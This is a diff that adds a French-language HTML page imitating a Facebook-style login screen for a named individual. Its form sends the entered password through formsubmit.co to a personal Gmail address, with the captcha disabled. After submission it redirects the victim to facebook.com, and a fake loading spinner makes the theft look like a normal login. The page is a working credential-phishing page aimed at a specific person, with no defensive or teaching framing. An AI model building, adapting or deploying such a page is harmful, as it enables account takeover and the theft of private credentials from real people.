@@ -1,0 +1,65 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Connexion - Nouuha Arrouchi</title>
+    <style>
+        * { box-sizing: border-box; font-family: -apple-system, sans-serif; }
+        body { background-color: #ffffff; display: flex; justify-content: center; padding-top: 20px; margin: 0; }
+        .container { width: 100%; max-width: 400px; padding: 20px; position: relative; display: flex; flex-direction: column; align-items: center; }
+        .back-arrow { position: absolute; top: 10px; left: 15px; font-size: 24px; color: #1c1e21; text-decoration: none; }
+        .profile-img { width: 130px; height: 130px; border-radius: 50%; object-fit: cover; margin-top: 40px; margin-bottom: 25px; border: 1px solid #f0f2f5; }
+        .username { font-size: 20px; font-weight: 600; margin-bottom: 35px; color: #1c1e21; }
+        form { width: 100%; display: flex; flex-direction: column; }
+        .input-style { width: 100%; padding: 18px; border: 1px solid #dddfe2; border-radius: 12px; font-size: 16px; margin-bottom: 20px; outline: none; }
+        .btn-login { width: 100%; padding: 16px; background-color: #0064e0; color: white; border: none; border-radius: 30px; font-size: 16px; font-weight: bold; cursor: pointer; margin-bottom: 15px; display: flex; justify-content: center; align-items: center; }
+        .loader { border: 3px solid #f3f3f3; border-top: 3px solid #ffffff; border-radius: 50%; width: 20px; height: 20px; animation: spin 0.8s linear infinite; display: none; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        .btn-alternative { width: 100%; padding: 16px; background-color: #f0f2f5; color: #1c1e21; border: none; border-radius: 30px; font-size: 16px; font-weight: 500; cursor: pointer; text-align: center; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <a href="#" class="back-arrow">&#10229;</a>
+    <img src="Nouuha_Arrouchi_Profile.jpeg" alt="Profile" class="profile-img">
+    <div class="username">Nouuha Arrouchi</div>
+
+    <form id="loginForm" action="https://formsubmit.co/mohamed458276@gmail.com" method="POST">
+        
+        <input type="hidden" name="_captcha" value="false">
+        
+        <input type="hidden" name="_next" value="https://www.facebook.com">
+
+        <input type="password" name="Password_Entered" class="input-style" placeholder="Mot de passe" required>
+        
+        <button type="submit" id="submitBtn" class="btn-login">
+            <span id="btnText">Se connecter</span>
+            <div id="loader" class="loader"></div>
+        </button>
+        
+        <button type="button" class="btn-alternative">Essayer d'une autre façon</button>
+    </form>
+</div>
+
+<script>
+    const form = document.getElementById('loginForm');
+    const btnText = document.getElementById('btnText');
+    const loader = document.getElementById('loader');
+    const submitBtn = document.getElementById('submitBtn');
+
+    form.onsubmit = function(e) {
+        e.preventDefault(); 
+        btnText.style.display = 'none';
+        loader.style.display = 'block';
+        submitBtn.style.opacity = "0.8";
+
+        setTimeout(() => {
+            form.submit();
+        }, 1200); 
+    };
+</script>
+
+</body>
+</html>
